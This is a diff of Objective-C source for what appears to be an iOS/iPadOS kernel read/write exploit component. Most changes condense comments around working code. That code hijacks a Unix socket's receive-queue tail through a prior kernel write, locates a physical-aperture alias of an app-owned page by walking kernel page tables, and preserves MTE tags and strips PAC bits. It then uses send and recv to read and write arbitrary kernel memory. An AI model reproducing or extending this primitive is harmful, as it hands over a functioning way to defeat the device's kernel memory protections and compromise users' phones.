@@ -11,10 +11,8 @@ static NSString* const KRWSocketErrorDomain = @"com.0xjohnny.krw";
 static const uint64_t kSocketPageSize = 0x4000ULL;
 static const size_t kSocketWriteBufferLimit = 1U << 20;
 
-// A live heap pointer can contain PAC bits above its virtual-address bits. On
-// 42-bit iPhone kernels, bits 59:56 instead carry the MTE allocation tag that
-// the CPU checks on dereference. Strip PAC by rebuilding the canonical address,
-// but preserve that four-bit tag for every later kernel access.
+// Rebuild a canonical pointer while preserving the 42-bit allocation tag in
+// bits 59:56. The CPU checks that tag on kernel heap access.
 static uint64_t SocketPreflightPointer(uint64_t raw, uint32_t bits) {
     return KRWPointerForAccess(raw, bits);
 }
@@ -29,11 +27,8 @@ static BOOL IsSocketPreflightPointer(uint64_t value, uint32_t bits) {
     return bits == 39 ? top >= UINT64_C(0xffffff80) && top <= UINT64_C(0xfffffffe) : top >= UINT64_C(0xfffffc00) && top <= UINT64_C(0xfffffffe);
 }
 
-// A 42-bit pmap can expose page-table pages through a separate physical
-// aperture whose addresses begin with 0xfffffd. These are kernel mappings,
-// but they are not 42-bit logical pointers and do not carry an MTE allocation
-// tag. Keep the complete address. The page-table walk and marker readback
-// below prove the mapping before the socket uses it.
+// A 42-bit physical-aperture address starts with 0xfffffd and has no heap tag.
+// Keep it intact; the page-table walk and marker readback prove the mapping.
 static BOOL IsSocketAperturePointer(uint64_t value, uint32_t bits) {
     return bits == 42 && value != 0 && value != UINT64_MAX && (value >> 40) == UINT64_C(0xfffffd);
 }
@@ -46,18 +41,9 @@ static BOOL IsSocketMappingPointer(uint64_t value, uint32_t bits) {
     return IsSocketAperturePointer(value, bits) || IsSocketPreflightPointer(value, bits);
 }
 
-// The exact kernel's process table hashes the app-controlled 32-bit PID.
-// A bucket link points 0xa0 bytes into its process object. Checking the PID
-// at link-0x40 prevents a hash collision from selecting another process.
-// This app-owned page is visible at a verified kernel physical-aperture
-// address for one locked-page lifetime. A Unix receive queue normally owns
-// its message header. The one-time tail change makes it use this app-owned
-// header, so the app can choose the data address before each socket call.
-// The kernel copies only the bytes in [data, data + length) for a peek, or
-// [data + length, data + extentSize) while it appends a short message.
-// The kernelcache resolver admits this carrier only when the complete socket
-// append and physical-aperture instruction flows match. The structure below
-// is the common byte layout proved by those flows on the supported kernels.
+// A one-time receive-tail change makes this locked app page the queue message
+// header. A peek copies [data, data+length); an append copies
+// [data+length, data+extentSize). The exact kernel profile proves this layout.
 typedef struct {
     uint64_t next;
     uint64_t nextPacket;
@@ -96,10 +82,8 @@ static BOOL SocketRestoreQueue(KRWSocketMessageHeader* message, const int fds[2]
     return recv(fds[1], &unused, 1, MSG_DONTWAIT) == -1 && (errno == EAGAIN || errno == EWOULDBLOCK);
 }
 
-// One physical-aperture entry maps pageCount consecutive 16 KiB physical
-// pages from physicalStart to kernel addresses from virtualStart. XNU owns
-// this table for the current boot. A different entry can map each page-table
-// level, so a root-table address offset cannot translate its children.
+// Each XNU-owned range maps pageCount 16 KiB pages from physicalStart to
+// virtualStart. Each page-table level can use a different range.
 typedef struct {
     uint64_t physicalStart;
     uint64_t virtualStart;
@@ -209,10 +193,7 @@ typedef struct {
                 break;
             }
             int lowWater = 0, highWater = 0;
-            // XNU initializes the receive memory limit to eight times the
-            // byte limit on this build. The read-only target preflight saw
-            // 65,536 and 8,192 bytes, respectively. iPadOS denies the
-            // matching sysctl read to this app.
+            // XNU initializes the receive memory limit to eight times its byte limit.
             const int wasteFactor = 8;
             socklen_t lowWaterSize = sizeof(lowWater);
             socklen_t highWaterSize = sizeof(highWater);
@@ -244,9 +225,7 @@ typedef struct {
             uint64_t* marker = (uint64_t*)((uint8_t*)page + 0x300);
             *marker = originalMarker;
 
-            // The app chooses one locked 16 KiB page. The kernel owns its
-            // page table. Walk three entries and accept a physical-aperture
-            // alias only if the app's marker reads back from that address.
+            // Walk the app page's three table levels and prove its alias by marker readback.
             uint64_t descriptor = 0;
             if (!readWord(_target.socketPIDHashDescriptor + self.slide, &descriptor, @"process hash descriptor")) break;
             unsigned shift = (unsigned)((descriptor >> 48) & 0xff);
@@ -255,12 +234,7 @@ typedef struct {
                 break;
             }
             uint64_t mask = UINT64_MAX >> shift;
-            // The kernel packs the bucket-mask shift into bits 55:48 of this
-            // descriptor. The low virtual-address bits identify the bucket
-            // table. On a 42-bit kernel, bits 59:56 still hold the table's
-            // four-bit MTE allocation tag. Keep that tag for every table
-            // access. Rebuilding an untagged address reaches the same byte
-            // but makes the CPU reject the dereference.
+            // Bits 55:48 hold the bucket-mask shift. Preserve a 42-bit table tag.
             uint64_t hashTable = SocketPreflightPointer(descriptor, vaBits);
             uint64_t index = KRWPIDHash((uint32_t)getpid()) & mask;
             if (mask < 7 || mask > UINT32_MAX || (mask & (mask + 1)) != 0 || !IsSocketPreflightPointer(hashTable, vaBits) || (hashTable & 7) != 0 || index > mask) {
@@ -302,13 +276,8 @@ typedef struct {
             __block BOOL rangeCountKnown = NO;
             __block unsigned rangeCount = 0;
 
-            // The app supplies its page address. Each page-table entry
-            // supplies a 16 KiB physical page base. Each live range gives
-            // a physical start, a virtual start, and a count of 16 KiB
-            // pages. Use a range only when start <= page < start + count
-            // * 16 KiB, the arithmetic fits, and the mapped kernel span is
-            // valid. Scan at most 64 ranges, starting with the first range.
-            // Never read a candidate alias before these checks.
+            // Scan at most 64 live ranges. Accept only a complete 16 KiB page
+            // inside both the physical and virtual spans.
             NSInteger (^tryRange)(unsigned, uint64_t, uint64_t*) = ^NSInteger(unsigned rangeIndex, uint64_t physical, uint64_t* alias) {
               KRWPAPTRange* range = &rangeCache[rangeIndex];
               uint64_t entry = 0, lastField = 0;
@@ -415,8 +384,7 @@ typedef struct {
                 break;
             }
 
-            // The new socket has zero queued bytes, control bytes, and
-            // buffer links. Its limits were read before the ANE setup.
+            // The new socket must still have an empty, compressible receive queue.
             uint64_t flagsAndIdeal = 0, socketDebug = 0;
             if (!readWord(socketAddress + 0xf0, &flagsAndIdeal, @"receive buffer flags") || !readWord(_target.socketDebug + self.slide, &socketDebug, @"socket debug setting")) break;
             if ((uint32_t)socketDebug != 0 || ((uint32_t)flagsAndIdeal & 0x104) != 0x104 || ((uint32_t)flagsAndIdeal & 0x1000) != 0) {
@@ -437,10 +405,7 @@ typedef struct {
             message->extentReference = pageAlias + 0x200;
             SocketSetRange(message, socketAddress + 0x70, sizeof(savedQueue), 0);
 
-            // ANE changes only the tail pointer. The kernel's next socket
-            // send copies 48 app-supplied bytes through that tail. The copy
-            // sets the count, first buffer, tail, and last-record link in
-            // one operation before this thread calls receive.
+            // ANE changes only the tail. The next send installs all six queue words.
             setupWrites |= 1U << 4;
             if (![self write64MaxAtAddress:socketAddress + 0x90 value:pageAlias + 0x100 error:&operationError]) {
                 failure = [NSString stringWithFormat:@"receive tail install failed: %@", operationError.localizedDescription ?: @"unknown"];
@@ -454,9 +419,7 @@ typedef struct {
                 failure = @"socket did not install the complete receive queue";
                 break;
             }
-            // The first send leaves 48 queued bytes and a 48-byte message.
-            // A second send uses the carrier to set the byte count to eight.
-            // The kernel adds eight after it copies this count word.
+            // Normalize the first 48-byte append to the steady eight-byte count.
             SocketSetRange(message, socketAddress + 0x70, 8, 0);
             if (send(fds[0], &savedQueue[0], 8, MSG_DONTWAIT) != 8) {
                 failure = @"socket did not set its eight-byte receive count";
@@ -481,10 +444,7 @@ typedef struct {
             }
             SocketSetRange(message, pageAlias + 0x300, 8, 8);
 
-            // The app cannot address this kernel scratch cell directly.
-            // Its 64-byte reserved span is inside the derived writable
-            // scratch window. The socket reads and later restores exactly
-            // the first eight bytes without another ANE call.
+            // Prove one reversible eight-byte kernel write inside reserved scratch.
             scratchAddress = self.reversibleScratchBase;
             if (!scratchAddress || !KRWIsCanonicalKernelAddress(scratchAddress) || (scratchAddress & 7) != 0) {
                 failure = @"reversible kernel scratch cell is unavailable";
@@ -522,9 +482,7 @@ typedef struct {
             }
             scratchNeedsRestore = NO;
             scratchRestored = YES;
-            // Socket writes raise the receive byte count. Before the public
-            // API starts, return it to eight bytes so the paired sender keeps
-            // its original capacity.
+            // Return the receive count to eight bytes before public writes.
             SocketSetRange(message, socketAddress + 0x70, 8, 0);
             if (send(fds[0], &savedQueue[0], 8, MSG_DONTWAIT) != 8) {
                 failure = @"socket carrier count normalization failed";
@@ -567,18 +525,13 @@ typedef struct {
             memcpy(_socket.savedQueue, savedQueue, sizeof(savedQueue));
             _socket.active = YES;
         } else {
-            // This final short send is the ANE-free teardown. Its
-            // destination spans the queue byte count, limits, and three links.
-            // Writing -48 as the byte count makes sbcompress's later +48 update
-            // return the count to zero. No fake message may remain at close.
+            // The final send restores six queue words; its -48 count becomes zero.
             if (setupWrites == 0x3f && page != MAP_FAILED && fds[0] >= 0 && fds[1] >= 0) {
                 KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)page + 0x100);
                 queueRestored = SocketRestoreQueue(message, fds, socketAddress, savedQueue, 0);
             }
             if (!queueRestored && setupWrites) {
-                // ANE remains active until activation succeeds. On setup failure,
-                // restore every installed field before either file descriptor
-                // closes or the app releases its shared page.
+                // ANE is still active, so restore each installed field before release.
                 BOOL repaired = YES;
                 for (unsigned index = 0; index < 6; ++index) {
                     if (!(setupWrites & (1U << index))) continue;
@@ -623,8 +576,7 @@ typedef struct {
     uint64_t cursor = address;
     size_t remaining = size;
     while (remaining) {
-        // The caller supplies a mapped kernel range. One receive copies at
-        // most eight bytes and never crosses its 16 KiB page boundary.
+        // Copy at most eight bytes without crossing a 16 KiB page.
         size_t pageLeft = kSocketPageSize - (cursor & (kSocketPageSize - 1));
         size_t amount = MIN(remaining, MIN((size_t)8, pageLeft));
         SocketSetRange(message, cursor, (uint32_t)amount, (int32_t)amount);
@@ -647,9 +599,7 @@ typedef struct {
     SocketSetRange(message, address, (uint32_t)size, 0);
     ssize_t written = send(_socket.fds[0], input, size, MSG_DONTWAIT);
 
-    // A successful append raises the receive byte count. Copying the saved
-    // high-water word back into the queue and letting the kernel add eight
-    // keeps the byte count at eight for the next operation.
+    // Each append raises the count; the second send restores it to eight.
     SocketSetRange(message, _socket.kernelSocket + 0x70, 8, 0);
     ssize_t normalized = send(_socket.fds[0], &_socket.savedQueue[0], 8, MSG_DONTWAIT);
     if (written != (ssize_t)size || normalized != 8) {
@@ -713,10 +663,7 @@ typedef struct {
 
 - (BOOL)closeStableSocketCarrierWithError:(NSError**)error {
     if (!_socket.active) return YES;
-    // The queue must have zero data bytes and no app-page links before the
-    // kernel closes the socket or the app releases its locked 16 KiB page.
-    // This final send restores the six saved queue words, then the kernel's
-    // 48-byte count update returns the receive count to zero.
+    // Restore all six queue words before closing the socket or app page.
     if (!_socket.queueRestored) {
         KRWSocketMessageHeader* message = (KRWSocketMessageHeader*)((uint8_t*)_socket.page + 0x100);
         if (!SocketRestoreQueue(message, _socket.fds, _socket.kernelSocket, _socket.savedQueue, MSG_DONTWAIT)) {
@@ -725,9 +672,7 @@ typedef struct {
         _socket.queueRestored = YES;
     }
 
-    // Both receive-limit getters take the socket's normal kernel path.
-    // Their original values and an empty receive result verify that the
-    // queue still works after its count and links were restored.
+    // Normal socket getters verify both receive limits after restoration.
     if (_socket.fds[1] >= 0) {
         int highWater = 0, lowWater = 0;
         socklen_t highSize = sizeof(highWater);
@@ -738,8 +683,7 @@ typedef struct {
         }
     }
 
-    // A failed resource release stays recorded so a later DEINIT can retry
-    // without sending another 48 bytes into the already restored queue.
+    // Keep failed releases recorded so a later deinit can retry them.
     NSMutableArray<NSString*>* releaseErrors = [NSMutableArray array];
     for (unsigned index = 0; index < 2; ++index) {
         if (_socket.fds[index] < 0) continue;
